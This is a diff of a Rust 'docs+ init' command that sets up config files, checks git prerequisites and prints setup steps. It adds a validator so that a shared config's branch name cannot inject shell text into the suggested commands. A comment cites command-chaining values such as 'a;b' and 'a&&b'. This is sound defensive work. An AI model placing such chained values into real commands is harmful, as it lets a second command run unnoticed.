@@ -1,18 +1,18 @@
 //! `docs+ init`。導入の最初の一歩: `.docs-plus/config.toml` を作り、
 //! `.docs-plus/config.local.toml` を `.gitignore` に足す。
 //!
-//! - 成否は `Config::load` に頼らない（注意を出すためにだけ呼び、エラーでも止めない。設定ファイルが壊れていても、コミットが無くても動く）。
-//!   自動判定は `Config::load` と同じ関数を使う（`config::detect_docs_dir`・`config::origin_head_branch`）。
+//! - 成否は `Config::load` に頼らない（前提の確認のために呼び、エラーでも止めない。設定ファイルが壊れていても、コミットが無くても動く）。
+//!   自動判定は `Config::load` と同じ関数を使う（`config::detect_docs_dir`・`config::origin_head_branch`・`config::resolve_public_branch`）。
 //! - すでにあるものは書き換えない（`config.toml` は作るだけ、`.gitignore` は1行足すだけ）。
 //! - 前提（コミット・公開ブランチ・origin・設定ファイル）を確かめ、足りなければ手順を案内する。前提が欠けていてもエラーにしない。
-//!   `Config::load` は設定ファイルを作った後に呼び（注意と前提の確認）、失敗しても止めない。
+//!   `Config::load` は設定ファイルを作った後に呼び、失敗しても止めない（失敗したときだけ、公開ブランチを読める範囲で決め直す）。
 //! - ネットワークに出ない（fetch・push をしない）。状態 DB（`.git/docs-plus/`）も作らない。
 
 use std::path::{Path, PathBuf};
 
 use crate::config::{
     self, CONFIG_FILE, Config, DEFAULT_DOCS_DIRS, DEFAULT_PUBLIC_BRANCH, LOCAL_CONFIG_FILE,
-    Overrides, REMOTE,
+    Overrides, PublicBranchFrom, REMOTE,
 };
 use crate::error::{Code, Error, Result};
 use crate::git::Git;
@@ -92,19 +92,6 @@ pub struct InitReport {
     pub prereqs: Prereqs,
 }
 
-/// 前提の確認で使った公開ブランチを、どこから決めたか（`Config::load` の優先順位と同じ）。
-#[derive(Debug, Clone, Copy, PartialEq, Eq)]
-pub enum PrereqBranchFrom {
-    /// `.docs-plus/config.local.toml` の `[docs] public_branch`
-    LocalConfig,
-    /// `.docs-plus/config.toml` の `[docs] public_branch`
-    SharedConfig,
-    /// origin/HEAD が指すブランチ
-    OriginHead,
-    /// どれも無いので既定（main）
-    Default,
-}
-
 /// コミットの有無の確認結果。git の失敗と「コミット無し」を分ける。
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub enum Commits {
@@ -120,7 +107,13 @@ pub struct Prereqs {
     /// 確かめに使った公開ブランチ（設定ファイルの値、無ければ自動判定の値）
     pub public_branch: String,
     /// その公開ブランチをどこから決めたか
-    pub branch_from: PrereqBranchFrom,
+    pub branch_from: PublicBranchFrom,
+    /// `public_branch` を案内のコマンドにそのまま貼ってよい（git のブランチ名として正しく、シェルが解釈する文字を含まない）。
+    /// 設定ファイルに書かれた値は共有されるので、貼る前に確かめる。false のときはこの名前のコマンドを案内しない
+    pub branch_valid: bool,
+    /// 公開ブランチが origin/HEAD から決まったが、`origin/<公開ブランチ>` が無い（GitHub で既定のブランチの名前を
+    /// 変えたあとの古い clone など）。origin/HEAD の記録が古いので、この名前を push で作り直す案内をしない
+    pub origin_head_stale: bool,
     /// どこかの ref にコミットが1つ以上あるか
     pub commits: Commits,
     /// ローカルの公開ブランチ（`refs/heads/<公開ブランチ>`）がある。読み書きの基準（OPEN_DECISIONS #20）
@@ -130,7 +123,7 @@ pub struct Prereqs {
     /// remote の origin がある
     pub has_origin: bool,
     /// 設定（`config.toml`・`config.local.toml`）を読み込めなかった理由（`Config::load` のエラーの文）。読めたら None。
-    /// init は止めず表示で知らせる（status や search などは同じエラーで止まる）。設定を読むのはここだけ
+    /// init は止めず表示で知らせる（status や search などは同じエラーで止まる）
     pub config_error: Option<String>,
     /// `HEAD` がコミットを指す（`git branch <名前>` で今のブランチから作れる）。
     /// fetch しただけでローカルにブランチが無いときは false
@@ -152,6 +145,7 @@ impl Prereqs {
     /// 確かめられる前提がすべて済んでいるか（コミット・ローカルと origin の公開ブランチ・origin・設定ファイル）。
     pub fn ok(&self) -> bool {
         self.commits == Commits::Yes
+            && self.branch_valid
             && self.local_public
             && self.origin_public
             && self.has_origin
@@ -198,12 +192,12 @@ pub fn run(o: &Overrides) -> Result<InitReport> {
     let mut prereqs = check_prereqs(&git);
     prereqs.own_gitignore = has_own_gitignore_lines(&root);
     // 監査の例はチームで共有するので、config.toml だけを見る（人ごとの config.local.toml は混ぜない）。
-    // 読めなければ自動判定の値を使う（読めないことは prereqs.config_error で知らせる）
+    // 知らないキーなどで読み込めなくても、値だけ拾えれば使う（読めないことは prereqs.config_error で知らせる）
     let public_branch = match &config {
         ConfigOutcome::Created(d) => d.public_branch.clone(),
         ConfigOutcome::AlreadyExists => {
-            let shared = config::shared_public_branch(&git).ok().flatten();
-            config::resolve_public_branch(&git, shared.as_deref())
+            let shared = file_public_branch(&root.join(CONFIG_FILE));
+            config::resolve_public_branch(&git, None, shared.as_deref()).0
         }
     };
     Ok(InitReport {
@@ -217,18 +211,28 @@ pub fn run(o: &Overrides) -> Result<InitReport> {
     })
 }
 
-/// 前提を確かめる。設定は `Config::load` で 1 回だけ読み（`--docs-dir` は渡さない。設定の `dirs` が
+/// 前提を確かめる。設定は `Config::load` で読み（`--docs-dir` は渡さない。設定の `dirs` が
 /// 引数の値で隠れないように。`--docs-dir` は作った config.toml に入っている）、失敗しても止めず、理由を持って続ける。
-/// 公開ブランチは `Config::load` と同じ優先順位（config.local.toml → config.toml → origin/HEAD → main）で、
-/// 設定ファイルが壊れていても読める範囲で決める。設定ファイルを作った後に呼ぶ。
+/// 公開ブランチは、読めたら `Config::load` の値。読めなければ、同じ優先順位で読める範囲で決める。
+/// 設定ファイルを作った後に呼ぶ。
 fn check_prereqs(git: &Git) -> Prereqs {
-    let (public_branch, branch_from) = prereq_public_branch(git);
-    let config_error = Config::load(&Overrides {
+    let loaded = Config::load(&Overrides {
         repo: Some(git.root().to_path_buf()),
         docs_dir: None,
-    })
-    .err()
-    .map(|e| e.message);
+    });
+    let (public_branch, branch_from) = match &loaded {
+        Ok(c) => (c.public_branch.clone(), c.public_branch_from),
+        Err(_) => tolerant_public_branch(git),
+    };
+    let config_error = loaded.err().map(|e| e.message);
+    // 設定ファイルの値は共有されるので、案内のコマンドに貼る前に確かめる。
+    // git のブランチ名として正しくても、`a;b` や `a&&b` のようにシェルが解釈する文字は含められる
+    let branch_valid = public_branch
+        .chars()
+        .all(|c| c.is_alphanumeric() || matches!(c, '.' | '_' | '/' | '-'))
+        && git
+            .text(&["check-ref-format", "--branch", &public_branch])
+            .is_ok_and(|name| name == public_branch);
     // 読み書きの基準（OPEN_DECISIONS #20）と、origin の公開ブランチ（直近の fetch の時点）
     let local_public = git
         .resolve_commit(&format!("refs/heads/{public_branch}"))
@@ -245,8 +249,10 @@ fn check_prereqs(git: &Git) -> Prereqs {
         .map(str::to_string)
         .collect();
     Prereqs {
+        origin_head_stale: branch_from == PublicBranchFrom::OriginHead && !origin_public,
         public_branch,
         branch_from,
+        branch_valid,
         commits: commit_state(git.text(&["rev-list", "-n", "1", "--all"])),
         local_public,
         origin_public,
@@ -278,6 +284,11 @@ fn origin_branches(git: &Git) -> Vec<String> {
         .unwrap_or_default()
 }
 
+/// init が `.gitignore` に書く行と同じ意味の行（`/` 始まりも同じファイルを指す）。行末の空白は除いた行を渡す。
+fn is_init_gitignore_line(line: &str) -> bool {
+    line == LOCAL_CONFIG_FILE || line.strip_prefix('/') == Some(LOCAL_CONFIG_FILE)
+}
+
 /// `.gitignore` に init が書く行（`config.local.toml`）以外の行がある（空行は数えない。改行コードや末尾の改行の有無は問わない）。
 /// 読めない・UTF-8 でないときは、自分で書いた行があるものとして扱う（案内を省いて行を失わせるより、余計に出す方がよい）。
 fn has_own_gitignore_lines(root: &Path) -> bool {
@@ -288,7 +299,7 @@ fn has_own_gitignore_lines(root: &Path) -> bool {
                 .unwrap_or(&text)
                 .lines()
                 .map(str::trim_end)
-                .any(|l| !l.is_empty() && l != LOCAL_CONFIG_FILE),
+                .any(|l| !l.is_empty() && !is_init_gitignore_line(l)),
             Err(_) => true,
         },
         Err(e) => e.kind() != std::io::ErrorKind::NotFound,
@@ -315,31 +326,25 @@ fn file_public_branch(path: &Path) -> Option<String> {
         .map(str::to_string)
 }
 
-/// 公開ブランチを、`Config::load` と同じ優先順位で決める（config.local.toml → config.toml → origin/HEAD → main）。
-/// 設定ファイルは `Config` の形でなく toml::Table として読むので、知らないキーがあっても値を拾える。
-/// 値が空（空白だけ）のときは自動判定にする（`Config::load` と同じ）。
-fn prereq_public_branch(git: &Git) -> (String, PrereqBranchFrom) {
-    for (file, from) in [
-        (LOCAL_CONFIG_FILE, PrereqBranchFrom::LocalConfig),
-        (CONFIG_FILE, PrereqBranchFrom::SharedConfig),
-    ] {
-        if let Some(b) = file_public_branch(&git.root().join(file)) {
-            let b = b.trim();
-            if !b.is_empty() {
-                return (b.to_string(), from);
-            }
-            break;
-        }
-    }
-    match detect_public_branch(git) {
-        (b, BranchFrom::OriginHead) => (b, PrereqBranchFrom::OriginHead),
-        (b, BranchFrom::Default) => (b, PrereqBranchFrom::Default),
-    }
+/// `Config::load` が失敗したときの公開ブランチ。優先順位は `Config::load` と同じ `config::resolve_public_branch` で、
+/// 設定ファイルを `Config` の形でなく toml::Table として読むので、知らないキーがあっても値を拾える。
+fn tolerant_public_branch(git: &Git) -> (String, PublicBranchFrom) {
+    let value = |file: &str| file_public_branch(&git.root().join(file));
+    config::resolve_public_branch(
+        git,
+        value(LOCAL_CONFIG_FILE).as_deref(),
+        value(CONFIG_FILE).as_deref(),
+    )
 }
 
-/// origin/HEAD が指すブランチ。無ければ main。`Config::load` と同じ判定。
+/// origin/HEAD が指すブランチ。無ければ main。`Config::load` の自動判定と同じだが、
+/// 指す先の `origin/<ブランチ>` が無い（消えたブランチを指したままの）ときは使わない。
+/// 使うと、消えた名前を `config.toml` に書き込んでしまう。
 fn detect_public_branch(git: &Git) -> (String, BranchFrom) {
-    match config::origin_head_branch(git) {
+    match config::origin_head_branch(git).filter(|b| {
+        git.resolve_commit(&format!("refs/remotes/{REMOTE}/{b}"))
+            .is_some()
+    }) {
         Some(b) => (b, BranchFrom::OriginHead),
         None => (DEFAULT_PUBLIC_BRANCH.to_string(), BranchFrom::Default),
     }
@@ -457,11 +462,7 @@ fn gitignore_addition(existing: Option<&str>) -> Option<String> {
     // 先頭の BOM は行の一部ではない
     let text = text.strip_prefix('\u{feff}').unwrap_or(text);
     // git が取り除くのは行末の空白だけ（行頭に空白がある行はルールとして効かない）
-    let present = text
-        .lines()
-        .map(str::trim_end)
-        .any(|l| l == LOCAL_CONFIG_FILE || l.strip_prefix('/') == Some(LOCAL_CONFIG_FILE));
-    if present {
+    if text.lines().map(str::trim_end).any(is_init_gitignore_line) {
         return None;
     }
     let nl = if text.contains("\r\n") { "\r\n" } else { "\n" };
@@ -750,24 +751,100 @@ fn list_branches(branches: &[String]) -> String {
 
 fn branch_from_label(p: &Prereqs) -> &'static str {
     match p.branch_from {
-        PrereqBranchFrom::LocalConfig => ".docs-plus/config.local.toml の public_branch",
-        PrereqBranchFrom::SharedConfig => ".docs-plus/config.toml の public_branch",
-        PrereqBranchFrom::OriginHead => "origin/HEAD が指すブランチ",
-        PrereqBranchFrom::Default => "origin/HEAD が無いので既定",
+        PublicBranchFrom::LocalConfig => ".docs-plus/config.local.toml の public_branch",
+        PublicBranchFrom::SharedConfig => ".docs-plus/config.toml の public_branch",
+        PublicBranchFrom::OriginHead => "origin/HEAD が指すブランチ",
+        PublicBranchFrom::Default => "origin/HEAD が無いので既定",
+    }
+}
+
+/// 手順の行を足す（`depth` が深いほど字下げする）。
+fn step(l: &mut Vec<String>, depth: usize, text: String) {
+    l.push(format!("{STEP}{}{text}", "  ".repeat(depth)));
+}
+
+/// 公開ブランチの値を決めたファイル。`config.local.toml` の値は `config.toml` より優先されるので、書き換えるのはこちら。
+fn branch_file(p: &Prereqs) -> &'static str {
+    if p.branch_from == PublicBranchFrom::LocalConfig {
+        LOCAL_CONFIG_FILE
+    } else {
+        CONFIG_FILE
+    }
+}
+
+/// init が作った `.gitignore`・`config.toml` と同じ名前のファイルが GitHub 側にあると、origin のブランチを
+/// 取り出す操作（`then`。`then_short` は文中の短い呼び方）は、まだ追跡していない同じ名前のファイルを
+/// 上書きしないので止まる。退避してから進める案内。退避するファイルが無ければ None。
+fn move_aside_note(p: &Prereqs, then: &str, then_short: &str) -> Option<String> {
+    let aside: Vec<&str> = [GITIGNORE_FILE, CONFIG_FILE]
+        .into_iter()
+        .filter(|f| p.add_files.iter().any(|a| a == f))
+        .collect();
+    if aside.is_empty() {
+        return None;
+    }
+    let names = aside.join("、");
+    // 1 つだけのときは「どちらか」と言わない。2 つのときは、片方だけでも止まることが読み取れるようにする
+    let mut text = if aside.len() == 1 {
+        format!(
+            "GitHub 側にも {names} があると、そのあとの {then} は、ここにある {names} で止まります。{names} を退避してから {then_short} し、もう一度 docs-plus init を実行してください"
+        )
+    } else {
+        format!(
+            "GitHub 側に {names} のどちらかがあれば（片方だけでも）、そのあとの {then} は、GitHub 側にあるものと同じ名前の、ここのファイルで止まります。GitHub 側にあるものと同じ名前のファイルを退避してから {then_short} し、もう一度 docs-plus init を実行してください"
+        )
+    };
+    if aside.contains(&GITIGNORE_FILE) && p.own_gitignore {
+        text.push_str(&format!(
+            "。{GITIGNORE_FILE} を退避したとき、{GITIGNORE_FILE} に自分で書いた行は、{then_short} のあとの {GITIGNORE_FILE} には入りません（GitHub 側の内容になります）。要る行は、退避した {GITIGNORE_FILE} から戻してください"
+        ));
+    }
+    Some(text)
+}
+
+/// 「設定ファイル」の前提の行。
+fn config_lines(p: &Prereqs, shown: &str, l: &mut Vec<String>) {
+    match &p.config_error {
+        None => l.push("  [済] 設定ファイルを読めます".to_string()),
+        Some(e) => {
+            // 2行目以降は手順と同じ深さに字下げして続ける
+            let mut it = e.lines();
+            l.push(format!(
+                "  [未] 設定の読み込みに失敗しました: {}",
+                it.next().unwrap_or("")
+            ));
+            for rest in it {
+                l.push(format!("{STEP}{rest}"));
+            }
+            step(
+                l,
+                0,
+                format!(
+                    "直さないと、status や search などがこのエラーで止まります。docs-plus sync も同じエラーで止まるので、先に設定ファイルを直すか、消してから docs-plus init をやり直してください。ほかの前提は、公開ブランチ {shown} で確かめました"
+                ),
+            );
+        }
     }
 }
 
 /// 「前提の確認」の節の行。上から順に実行すれば済む並び（コミット → 公開ブランチ → origin → 設定ファイル）にする。
+/// ただし設定を読めないときは、設定ファイルを先頭に出す（公開ブランチの手順の `docs-plus sync` も同じエラーで止まるため）。
 fn prereq_lines(p: &Prereqs) -> Vec<String> {
-    let b = &p.public_branch;
-    let mut l = vec!["前提の確認:".to_string()];
-    let step = |l: &mut Vec<String>, depth: usize, text: String| {
-        l.push(format!("{STEP}{}{text}", "  ".repeat(depth)));
+    // `b` を使うコマンドの行は、`p.branch_valid` のときだけ作る。そうでない値は、表示のために見える形にする
+    let shown = if p.branch_valid {
+        p.public_branch.clone()
+    } else {
+        format!("「{}」", config::escape_hidden(&p.public_branch))
     };
+    let b = &shown;
+    let mut l = vec!["前提の確認:".to_string()];
     l.push(format!(
         "  確かめる公開ブランチ: {b}（{}）",
         branch_from_label(p)
     ));
+    if p.config_error.is_some() {
+        config_lines(p, b, &mut l);
+    }
 
     // コミット
     let no_commits = p.commits == Commits::No;
@@ -802,10 +879,10 @@ fn prereq_lines(p: &Prereqs) -> Vec<String> {
                 step(&mut l, 1, format!("git add {}", files.join(" ")));
                 step(&mut l, 1, "git commit -m \"docs+ を導入する\"".into());
             }
-            if p.current_branch.as_deref() != Some(b.as_str()) {
+            if p.branch_valid && p.current_branch.as_deref() != Some(b.as_str()) {
                 step(&mut l, 1, format!("git branch -M {b}"));
             }
-            if p.has_origin {
+            if p.branch_valid && p.has_origin {
                 step(&mut l, 1, format!("git push -u {REMOTE} {b}"));
             }
             // init は fetch しないので、GitHub 側にだけコミットがある（README を足して作ったなど）ことは分からない。
@@ -822,44 +899,35 @@ fn prereq_lines(p: &Prereqs) -> Vec<String> {
                     "GitHub のリポジトリにすでにコミットがあるとき（README を足して作ったなど）は、この手順の代わりに {add_origin}git fetch {REMOTE} のあとで、もう一度 docs-plus init を実行してください"
                 ),
             );
-            // fetch のあとの sync は、まだ追跡していない同じ名前のファイルを上書きしないので止まる
-            let aside: Vec<&str> = [GITIGNORE_FILE, CONFIG_FILE]
-                .into_iter()
-                .filter(|f| p.add_files.iter().any(|a| a == f))
-                .collect();
-            if !aside.is_empty() {
-                let names = aside.join("、");
-                // 1 つだけのときは「どちらか」と言わない。2 つのときは、片方だけでも止まることが読み取れるようにする
-                let mut text = if aside.len() == 1 {
-                    format!(
-                        "GitHub 側にも {names} があると、そのあとの docs-plus sync は、ここにある {names} で止まります。{names} を退避してから sync し、もう一度 docs-plus init を実行してください"
-                    )
-                } else {
-                    format!(
-                        "GitHub 側に {names} のどちらかがあれば（片方だけでも）、そのあとの docs-plus sync は、GitHub 側にあるものと同じ名前の、ここのファイルで止まります。GitHub 側にあるものと同じ名前のファイルを退避してから sync し、もう一度 docs-plus init を実行してください"
-                    )
-                };
-                if aside.contains(&GITIGNORE_FILE) && p.own_gitignore {
-                    text.push_str(&format!(
-                        "。{GITIGNORE_FILE} を退避したとき、{GITIGNORE_FILE} に自分で書いた行は、sync のあとの {GITIGNORE_FILE} には入りません（GitHub 側の内容になります）。要る行は、退避した {GITIGNORE_FILE} から戻してください"
-                    ));
-                }
+            if let Some(text) = move_aside_note(p, "docs-plus sync", "sync") {
                 step(&mut l, 0, text);
             }
             // ローカルで初期コミットを作ってから push を断られることが多い。ただの git pull は
             // 関係のない履歴として止まるので、--rebase でローカルのコミットを載せ直す
-            step(
-                &mut l,
-                0,
-                format!(
-                    "初期コミットは「変更は PR を通す」の例外です。ブランチ保護などで直接 push できないときは、GitHub の画面で README を作って最初のコミットにし、git pull --rebase {REMOTE} {b} で取り込んでください（ローカルで作ったコミットは、その上に載せ直されます。それは PR で入れます）"
-                ),
-            );
+            if p.branch_valid {
+                step(
+                    &mut l,
+                    0,
+                    format!(
+                        "初期コミットは「変更は PR を通す」の例外です。ブランチ保護などで直接 push できないときは、GitHub の画面で README を作って最初のコミットにし、git pull --rebase {REMOTE} {b} で取り込んでください（ローカルで作ったコミットは、その上に載せ直されます。それは PR で入れます）"
+                    ),
+                );
+            }
         }
     }
 
     // 公開ブランチ
-    if no_commits {
+    if !p.branch_valid {
+        l.push(format!("  [未] 公開ブランチの名前として使えません: {b}"));
+        step(
+            &mut l,
+            0,
+            format!(
+                "{} の public_branch に、ブランチ名として使える値（英数字と . _ / - だけ）を書いてください。直すまで、この値を使うコマンドは案内しません",
+                branch_file(p)
+            ),
+        );
+    } else if no_commits {
         l.push(format!(
             "  [未] 公開ブランチ {b} はまだありません（初期コミットで作られます）"
         ));
@@ -867,6 +935,26 @@ fn prereq_lines(p: &Prereqs) -> Vec<String> {
         l.push(format!(
             "  [?] 公開ブランチ {b} の有無を確かめられませんでした（コミットの有無を確かめられなかったため）"
         ));
+    } else if p.origin_head_stale {
+        // 消えたブランチを push で作り直すと、GitHub 側に不要なブランチが戻ってしまう
+        l.push(format!(
+            "  [未] 公開ブランチ {b} は {REMOTE}/HEAD の記録から決めましたが、{REMOTE}/{b} がありません（GitHub で既定のブランチの名前を変えたあとの古い clone など。最後に fetch した時点の記録です）"
+        ));
+        step(
+            &mut l,
+            0,
+            format!("{REMOTE}/HEAD を今の既定のブランチに直す手順:"),
+        );
+        step(&mut l, 1, format!("git fetch {REMOTE}"));
+        step(&mut l, 1, format!("git remote set-head {REMOTE} -a"));
+        step(
+            &mut l,
+            0,
+            format!(
+                "そのあと、もう一度 docs-plus init を実行してください。別のブランチを公開ブランチにするときは、{} の public_branch に書いてください",
+                branch_file(p)
+            ),
+        );
     } else if p.local_public && p.origin_public {
         l.push(format!(
             "  [済] 公開ブランチ {b} があります（ローカルと {REMOTE}/{b}）"
@@ -895,6 +983,12 @@ fn prereq_lines(p: &Prereqs) -> Vec<String> {
         l.push(format!(
             "  [未] 公開ブランチ {b} がローカルにありません（{REMOTE}/{b} はあります）"
         ));
+        // HEAD にコミットが無いと、sync は origin のブランチを作業ツリーに取り出す
+        if !p.head_commit
+            && let Some(text) = move_aside_note(p, "docs-plus sync", "sync")
+        {
+            step(&mut l, 0, text);
+        }
         step(&mut l, 0, "ローカルに作る手順:".into());
         step(&mut l, 1, "docs-plus sync".into());
     } else {
@@ -916,8 +1010,12 @@ fn prereq_lines(p: &Prereqs) -> Vec<String> {
             };
             let head_no_commit =
                 format!("今のブランチにはまだコミットが無いので、git branch {b} は使えません。");
+            let aside = move_aside_note(p, "git switch -c", "git switch -c");
             if let Some((from, what)) = chosen {
                 step(&mut l, 0, format!("{head_no_commit}{what}から作ります"));
+                if let Some(text) = aside {
+                    step(&mut l, 0, text);
+                }
                 step(
                     &mut l,
                     0,
@@ -933,6 +1031,9 @@ fn prereq_lines(p: &Prereqs) -> Vec<String> {
                         list_branches(&p.origin_branches)
                     ),
                 );
+                if let Some(text) = aside {
+                    step(&mut l, 0, text);
+                }
                 step(
                     &mut l,
                     0,
@@ -956,17 +1057,12 @@ fn prereq_lines(p: &Prereqs) -> Vec<String> {
                 ),
             );
         }
-        // config.local.toml の値は config.toml より優先されるので、決めたファイルの方を書き換えてもらう
-        let file = if p.branch_from == PrereqBranchFrom::LocalConfig {
-            LOCAL_CONFIG_FILE
-        } else {
-            CONFIG_FILE
-        };
         step(
             &mut l,
             0,
             format!(
-                "{REMOTE} にあるブランチなど、別のブランチを公開ブランチにするときは、{file} の public_branch を書き換えてください"
+                "{REMOTE} にあるブランチなど、別のブランチを公開ブランチにするときは、{} の public_branch を書き換えてください",
+                branch_file(p)
             ),
         );
     }
@@ -984,30 +1080,13 @@ fn prereq_lines(p: &Prereqs) -> Vec<String> {
             1,
             format!("git remote add {REMOTE} <GitHub のリポジトリの URL>"),
         );
-        step(&mut l, 1, format!("git push -u {REMOTE} {b}"));
+        if p.branch_valid {
+            step(&mut l, 1, format!("git push -u {REMOTE} {b}"));
+        }
     }
 
-    // 設定ファイル
-    match &p.config_error {
-        None => l.push("  [済] 設定ファイルを読めます".to_string()),
-        Some(e) => {
-            // 2行目以降は手順と同じ深さに字下げして続ける
-            let mut it = e.lines();
-            l.push(format!(
-                "  [未] 設定の読み込みに失敗しました: {}",
-                it.next().unwrap_or("")
-            ));
-            for rest in it {
-                l.push(format!("{STEP}{rest}"));
-            }
-            step(
-                &mut l,
-                0,
-                format!(
-                    "直さないと、status や search などがこのエラーで止まります。設定ファイルを直すか、消してから docs-plus init をやり直してください。ほかの前提は、上の公開ブランチ {b} で確かめました"
-                ),
-            );
-        }
+    if p.config_error.is_none() {
+        config_lines(p, b, &mut l);
     }
 
     l.push(String::new());
@@ -1518,7 +1597,9 @@ mod tests {
     fn ok_prereqs() -> Prereqs {
         Prereqs {
             public_branch: "main".into(),
-            branch_from: PrereqBranchFrom::OriginHead,
+            branch_from: PublicBranchFrom::OriginHead,
+            branch_valid: true,
+            origin_head_stale: false,
             commits: Commits::Yes,
             local_public: true,
             origin_public: true,
@@ -1713,7 +1794,7 @@ mod tests {
         assert_eq!(
             prereqs_of(&repo.clone),
             Prereqs {
-                branch_from: PrereqBranchFrom::SharedConfig,
+                branch_from: PublicBranchFrom::SharedConfig,
                 origin_head: Some("main".into()),
                 ..ok_prereqs()
             }
@@ -1728,7 +1809,7 @@ mod tests {
             prereqs_of(tmp.path()),
             Prereqs {
                 // origin/HEAD が無いので config.toml に public_branch は書かれず、既定の main で確かめる
-                branch_from: PrereqBranchFrom::Default,
+                branch_from: PublicBranchFrom::Default,
                 commits: Commits::No,
                 local_public: false,
                 origin_public: false,
@@ -1751,7 +1832,7 @@ mod tests {
         let e = r.prereqs.config_error.as_deref().unwrap();
         assert!(e.contains("config.toml"), "{e}");
         assert_eq!(r.prereqs.public_branch, "main");
-        assert_eq!(r.prereqs.branch_from, PrereqBranchFrom::OriginHead);
+        assert_eq!(r.prereqs.branch_from, PublicBranchFrom::OriginHead);
         assert_eq!(r.prereqs.commits, Commits::Yes);
         assert!(r.prereqs.has_origin);
     }
@@ -1875,7 +1956,37 @@ mod tests {
         );
         let l2 = t.lines().find(|l| l.contains("line2")).unwrap();
         assert!(l2.starts_with(' '), "{t}");
-        assert!(t.contains("上の公開ブランチ main で確かめました"), "{t}");
+        assert!(t.contains("公開ブランチ main で確かめました"), "{t}");
+    }
+
+    #[test]
+    fn config_error_comes_before_the_steps_that_depend_on_it() {
+        // 設定を読めないとき、公開ブランチの手順（docs-plus sync）も同じエラーで止まるので、設定を先に直してもらう
+        let broken = lines_of(&Prereqs {
+            config_error: Some("X を読めません".into()),
+            local_public: false,
+            origin_public: true,
+            ..ok_prereqs()
+        });
+        assert!(
+            pos(&broken, "設定の読み込みに失敗しました") < pos(&broken, "docs-plus sync\n"),
+            "{broken}"
+        );
+        assert!(
+            pos(&broken, "設定の読み込みに失敗しました") < pos(&broken, "[済] コミットがあります"),
+            "{broken}"
+        );
+        assert_eq!(broken.matches("設定の読み込みに失敗しました").count(), 1);
+        // 読めるときは、これまでどおり最後
+        let fine = lines_of(&Prereqs {
+            local_public: false,
+            origin_public: true,
+            ..ok_prereqs()
+        });
+        assert!(
+            pos(&fine, "docs-plus sync\n") < pos(&fine, "[済] 設定ファイルを読めます"),
+            "{fine}"
+        );
     }
 
     #[test]
@@ -1928,7 +2039,7 @@ mod tests {
         assert!(pr.local_public);
         assert!(!pr.origin_public);
         assert!(!pr.ok());
-        assert_eq!(pr.branch_from, PrereqBranchFrom::SharedConfig);
+        assert_eq!(pr.branch_from, PublicBranchFrom::SharedConfig);
     }
 
     fn write_cfg(root: &Path, name: &str, text: &str) {
@@ -1957,14 +2068,14 @@ mod tests {
         let git_ = Git::discover(root).unwrap();
         // 何も無ければ origin/HEAD
         assert_eq!(
-            prereq_public_branch(&git_),
-            ("main".into(), PrereqBranchFrom::OriginHead)
+            tolerant_public_branch(&git_),
+            ("main".into(), PublicBranchFrom::OriginHead)
         );
         // 共通の設定
         write_cfg(root, CONFIG_FILE, "[docs]\npublic_branch = \"shared\"\n");
         assert_eq!(
-            prereq_public_branch(&git_),
-            ("shared".into(), PrereqBranchFrom::SharedConfig)
+            tolerant_public_branch(&git_),
+            ("shared".into(), PublicBranchFrom::SharedConfig)
         );
         // 人ごとの設定が優先
         write_cfg(
@@ -1973,19 +2084,20 @@ mod tests {
             "[docs]\npublic_branch = \"mine\"\n",
         );
         assert_eq!(
-            prereq_public_branch(&git_),
-            ("mine".into(), PrereqBranchFrom::LocalConfig)
+            tolerant_public_branch(&git_),
+            ("mine".into(), PublicBranchFrom::LocalConfig)
         );
         // どちらも Config::load の結果と一致する
+        let loaded = Config::load(&ov(root)).unwrap();
         assert_eq!(
-            Config::load(&ov(root)).unwrap().public_branch,
-            "mine".to_string()
+            (loaded.public_branch, loaded.public_branch_from),
+            ("mine".to_string(), PublicBranchFrom::LocalConfig)
         );
         // 人ごとの設定が壊れた TOML なら共通の設定へ
         write_cfg(root, LOCAL_CONFIG_FILE, "これは = [壊れた\n");
         assert_eq!(
-            prereq_public_branch(&git_),
-            ("shared".into(), PrereqBranchFrom::SharedConfig)
+            tolerant_public_branch(&git_),
+            ("shared".into(), PublicBranchFrom::SharedConfig)
         );
         // 知らないキーがあっても値は拾える（Config::load は失敗する）
         write_cfg(
@@ -1996,15 +2108,15 @@ mod tests {
         write_cfg(root, LOCAL_CONFIG_FILE, "");
         assert!(Config::load(&ov(root)).is_err());
         assert_eq!(
-            prereq_public_branch(&git_),
-            ("shared".into(), PrereqBranchFrom::SharedConfig)
+            tolerant_public_branch(&git_),
+            ("shared".into(), PublicBranchFrom::SharedConfig)
         );
         // 空の値は自動判定（人ごとの空が共通の値より優先。Config::load と同じ）
         write_cfg(root, LOCAL_CONFIG_FILE, "[docs]\npublic_branch = \"  \"\n");
         write_cfg(root, CONFIG_FILE, "[docs]\npublic_branch = \"shared\"\n");
         assert_eq!(
-            prereq_public_branch(&git_),
-            ("main".into(), PrereqBranchFrom::OriginHead)
+            tolerant_public_branch(&git_),
+            ("main".into(), PublicBranchFrom::OriginHead)
         );
         assert_eq!(Config::load(&ov(root)).unwrap().public_branch, "main");
     }
@@ -2013,15 +2125,15 @@ mod tests {
     fn prereq_lines_show_where_branch_came_from() {
         for (from, want) in [
             (
-                PrereqBranchFrom::LocalConfig,
+                PublicBranchFrom::LocalConfig,
                 "config.local.toml の public_branch",
             ),
             (
-                PrereqBranchFrom::SharedConfig,
+                PublicBranchFrom::SharedConfig,
                 "config.toml の public_branch",
             ),
-            (PrereqBranchFrom::OriginHead, "origin/HEAD が指すブランチ"),
-            (PrereqBranchFrom::Default, "origin/HEAD が無いので既定"),
+            (PublicBranchFrom::OriginHead, "origin/HEAD が指すブランチ"),
+            (PublicBranchFrom::Default, "origin/HEAD が無いので既定"),
         ] {
             let t = lines_of(&Prereqs {
                 branch_from: from,
@@ -2363,15 +2475,15 @@ mod tests {
                 ..ok_prereqs()
             })
         };
-        let t = missing(PrereqBranchFrom::LocalConfig);
+        let t = missing(PublicBranchFrom::LocalConfig);
         assert!(
             t.contains(".docs-plus/config.local.toml の public_branch を書き換えて"),
             "{t}"
         );
         for from in [
-            PrereqBranchFrom::SharedConfig,
-            PrereqBranchFrom::OriginHead,
-            PrereqBranchFrom::Default,
+            PublicBranchFrom::SharedConfig,
+            PublicBranchFrom::OriginHead,
+            PublicBranchFrom::Default,
         ] {
             let t = missing(from);
             assert!(
@@ -2406,5 +2518,187 @@ mod tests {
         assert!(!t.contains("[未] コミットがありません"), "{t}");
         assert!(!t.contains("初期コミットを作る手順"), "{t}");
         assert!(!t.contains("前提は済んでいます"), "{t}");
+    }
+
